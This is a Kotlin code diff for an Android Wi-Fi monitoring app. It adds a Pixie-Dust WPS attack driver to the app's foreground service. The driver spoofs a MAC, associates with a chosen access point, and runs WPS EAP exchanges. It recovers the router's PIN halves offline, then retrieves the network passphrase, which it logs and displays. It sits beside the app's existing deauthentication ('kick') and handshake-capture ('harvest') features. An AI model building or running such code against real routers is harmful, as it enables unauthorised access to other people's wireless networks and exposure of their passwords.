@@ -123,6 +123,19 @@ data class MonitorUiState(
     /** 🔑 The running (or just-finished, sticky result) harvest —
      *  MonitorHarvest.HarvestState, or null when none is. */
     val harvest: com.whyfi.app.usbmon.MonitorHarvest.HarvestState? = null,
+    /** 🪄 The WPS exchange (pixie dust) — phase for the UI, sticky result. */
+    val wps: WpsState? = null,
+)
+
+/** 🪄 One Pixie-Dust try: the phase for the 🪄 dialog, and the sticky
+ *  result (pin/psk set when the attack succeeded, error text when not). */
+data class WpsState(
+    val ap: String,
+    val ssid: String,
+    val phase: String,
+    val pin: String? = null,
+    val psk: String? = null,
+    val error: String? = null,
 )
 
 /** Counts each new radio reading from a pinned transmitter exactly once. */
@@ -1370,6 +1383,167 @@ class ScanForegroundService : Service() {
         _monitorState.update { it.copy(kick = null, harvest = state.copy(result = reason)) }
     }
 
+    // 🪄 Pixie dust (plan Task 6): the association + EAP-WSC exchange driver.
+    // One active radio op: wpsStart replaces a kick/harvest, and native
+    // refuses kickStart while armed (the review discipline).
+    private var wpsJob: kotlinx.coroutines.Job? = null
+    private var wpsOurMac: String = ""
+
+    fun wpsStart(ap: String, ssid: String, channel: Int): Int = synchronized(kickLock) {
+        if (!_monitorState.value.running) return@synchronized -1
+        harvestStop()
+        val arm = runCatching { UsbMonitorNative.wpsArm(ap, wpsOurMac(), channel) }.getOrDefault(-1)
+        if (arm != 0) return@synchronized -1
+        logMonitorEvent(WPS_START_EVENT, "ap=$ap ssid=$ssid channel=$channel our=${wpsOurMac()}")
+        _monitorState.update { it.copy(wps = WpsState(ap, ssid, "associating")) }
+        val ourMac = wpsOurMac()
+        wpsJob = serviceScope.launch(kotlinx.coroutines.Dispatchers.IO) {
+            try {
+                runWps(ap, ssid, ourMac)
+            } finally {
+                runCatching { UsbMonitorNative.wpsDisarm() }
+            }
+        }
+        return@synchronized 0
+    }
+
+    fun wpsStop() = synchronized(kickLock) {
+        wpsJob?.cancel()
+        wpsJob = null
+        runCatching { UsbMonitorNative.wpsDisarm() }
+        logMonitorEvent(WPS_RESULT_EVENT, "reason=user")
+        _monitorState.update { it.copy(wps = null) }
+    }
+
+    /** A locally administered MAC, stable for this process (the AP never sees
+     *  it change mid-mission; a reboot gets a new one — harmless). */
+    private fun wpsOurMac(): String {
+        if (wpsOurMac.isNotEmpty()) return wpsOurMac
+        val r = java.security.SecureRandom()
+        wpsOurMac = (listOf(0x02) + List(5) { r.nextInt(256) })
+            .joinToString(":") { "%02x".format(it) }
+        return wpsOurMac
+    }
+
+    private fun macBytes(mac: String): ByteArray = mac.split(':').map { it.toInt(16).toByte() }.toByteArray()
+
+    /** Drain native events: (kind, frame) pairs. */
+    private fun wpsDrain(): List<Pair<String, ByteArray>> =
+        runCatching { UsbMonitorNative.wpsEvents() }.getOrDefault("")
+            .lineSequence().filter { it.isNotBlank() }.mapNotNull { line ->
+                val i = line.indexOf('\t')
+                if (i <= 0) return@mapNotNull null
+                val hexd = line.substring(i + 1)
+                if (hexd.length % 2 != 0) return@mapNotNull null
+                runCatching {
+                    line.substring(0, i) to ByteArray(hexd.length / 2) { j ->
+                        ((Character.digit(hexd[2 * j], 16) shl 4) or Character.digit(hexd[2 * j + 1], 16)).toByte()
+                    }
+                }.getOrNull()
+            }.toList()
+
+    private fun wpsSend(frame: ByteArray): Boolean =
+        runCatching { UsbMonitorNative.wpsSend(frame) }.getOrDefault(0) == 1
+
+    /** One EAP exchange: associate, then pump the enrollee to its
+     *  conclusion. Retransmits the pending frame every 2 s; 30 s budget. */
+    private suspend fun wpsExchange(enrollee: com.whyfi.app.usbmon.WpsEnrollee, ap: String, our: String): com.whyfi.app.usbmon.WpsEnrollee.Step {
+        val apB = macBytes(ap)
+        val ourB = macBytes(our)
+        fun send(f: ByteArray) = wpsSend(f)
+        val deadline = System.nanoTime() + 30_000_000_000L
+        // Associate (auth, then assoc) with retransmit.
+        var authOk = false
+        var assocOk = false
+        var pending: ByteArray? = com.whyfi.app.usbmon.WpsFrames.authReq(ourB, apB)
+        var lastSend = 0L
+        var step: com.whyfi.app.usbmon.WpsEnrollee.Step = com.whyfi.app.usbmon.WpsEnrollee.Step.Send(emptyList())
+        while (System.nanoTime() < deadline && kotlinx.coroutines.currentCoroutineContext().isActive) {
+            val now = System.nanoTime()
+            pending?.let { p ->
+                if (now - lastSend > 1_500_000_000L) {
+                    if (send(p)) lastSend = now
+                }
+            }
+            if (pending == null && step is com.whyfi.app.usbmon.WpsEnrollee.Step.Send) {
+                // Feed any new frames; send the enrollee's output.
+                var sent = false
+                for (f in step.frames) if (send(com.whyfi.app.usbmon.WpsFrames.eapolToAp(f, ourB, apB))) sent = true
+                if (sent) lastSend = now
+                step = com.whyfi.app.usbmon.WpsEnrollee.Step.Send(emptyList())
+            }
+            kotlinx.coroutines.delay(120)
+            for ((kind, frame) in wpsDrain()) when (kind) {
+                "auth" -> if (!authOk) {
+                    val st = com.whyfi.app.usbmon.WpsFrames.authStatus(frame)
+                    if (st != null) {
+                        if (st != 0) return com.whyfi.app.usbmon.WpsEnrollee.Step.Failed("Auth refused ($st)")
+                        authOk = true
+                        pending = com.whyfi.app.usbmon.WpsFrames.assocReq(ourB, apB, _monitorState.value.wps?.ssid.orEmpty(),
+                            ByteArray(16) { it.toByte() })
+                        lastSend = 0
+                    }
+                }
+                "assoc" -> if (authOk && !assocOk) {
+                    val st = com.whyfi.app.usbmon.WpsFrames.assocStatus(frame)
+                    if (st != null) {
+                        if (st != 0) return com.whyfi.app.usbmon.WpsEnrollee.Step.Failed("Assoc refused ($st)")
+                        assocOk = true
+                        pending = null
+                        step = enrollee.start()
+                    }
+                }
+                "eapol" -> if (assocOk) {
+                    val payload = com.whyfi.app.usbmon.WpsFrames.eapolPayload(frame) ?: continue
+                    step = enrollee.onFrame(payload)
+                }
+            }
+            when (step) {
+                is com.whyfi.app.usbmon.WpsEnrollee.Step.Send -> {
+                    var sent = false
+                    for (f in step.frames) if (send(com.whyfi.app.usbmon.WpsFrames.eapolToAp(f, ourB, apB))) sent = true
+                    if (sent) { lastSend = now; step = com.whyfi.app.usbmon.WpsEnrollee.Step.Send(emptyList()) }
+                }
+                is com.whyfi.app.usbmon.WpsEnrollee.Step.ProbeDone,
+                is com.whyfi.app.usbmon.WpsEnrollee.Step.PinDone,
+                is com.whyfi.app.usbmon.WpsEnrollee.Step.Finished,
+                is com.whyfi.app.usbmon.WpsEnrollee.Step.Failed -> return step
+                else -> {}
+            }
+        }
+        return com.whyfi.app.usbmon.WpsEnrollee.Step.Failed("Timeout")
+    }
+
+    private suspend fun runWps(ap: String, ssid: String, our: String) {
+        fun setPhase(phase: String, pin: String? = null, psk: String? = null) {
+            _monitorState.update { it.copy(wps = WpsState(ap, ssid, phase, pin, psk)) }
+        }
+        setPhase("probe")
+        val probe = wpsExchange(com.whyfi.app.usbmon.WpsEnrollee(macBytes(our), macBytes(ap), ssid), ap, our)
+        val material = (probe as? com.whyfi.app.usbmon.WpsEnrollee.Step.ProbeDone)?.material
+            ?: return finishWps(ap, ssid, (probe as? com.whyfi.app.usbmon.WpsEnrollee.Step.Failed)?.reason ?: "probe failed")
+        val first = com.whyfi.app.usbmon.WpsPixie.recoverHalf(material, material.rHash1, material.rSNonce1)
+            ?: return finishWps(ap, ssid, "first PIN half not recoverable")
+        setPhase("second half")
+        val half = wpsExchange(com.whyfi.app.usbmon.WpsEnrollee(macBytes(our), macBytes(ap), ssid, knownFirstHalf = first), ap, our)
+        val pin = (half as? com.whyfi.app.usbmon.WpsEnrollee.Step.PinDone)?.pin
+            ?: return finishWps(ap, ssid, (half as? com.whyfi.app.usbmon.WpsEnrollee.Step.Failed)?.reason ?: "second half failed")
+        setPhase("full run", pin = pin)
+        val done = wpsExchange(com.whyfi.app.usbmon.WpsEnrollee(macBytes(our), macBytes(ap), ssid, knownPin = pin), ap, our)
+        val psk = (done as? com.whyfi.app.usbmon.WpsEnrollee.Step.Finished)?.psk
+        finishWps(ap, ssid, null, pin, psk)
+    }
+
+    private fun finishWps(ap: String, ssid: String, error: String?, pin: String? = null, psk: String? = null) {
+        logMonitorEvent(WPS_RESULT_EVENT,
+            "ap=$ap ssid=$ssid" + (pin?.let { " pin=$it" } ?: "") + (psk?.let { " psk=$it" } ?: "") +
+                (error?.let { " reason=$it" } ?: ""))
+        _monitorState.update {
+            it.copy(wps = it.wps?.copy(phase = "done", pin = pin, psk = psk, error = error)
+                ?: WpsState(ap, ssid, "done", pin, psk, error))
+        }
+    }
+
     /** The pair's mask: the target client's, or any client's for a BSS-wide
      *  harvest (a whole-BSS kick may bounce several clients into re-handshakes). */
     private fun harvestMask(target: MonitorKick.Target): Int? {
@@ -1697,6 +1871,12 @@ class ScanForegroundService : Service() {
 
         /** Mission log line for a 🔑 harvest ending (complete or timeout). */
         const val HARVEST_STOP_EVENT = "harvest_stop"
+
+        /** Mission log line for a 🪄 WPS exchange going live. */
+        const val WPS_START_EVENT = "wps_start"
+
+        /** Mission log line for a 🪄 WPS try ending (pin/psk or reason). */
+        const val WPS_RESULT_EVENT = "wps_result"
 
         /** Slice length for [interruptibleDelay] — the worst-case latency
          * between a remote stop arriving and the loop noticing. */
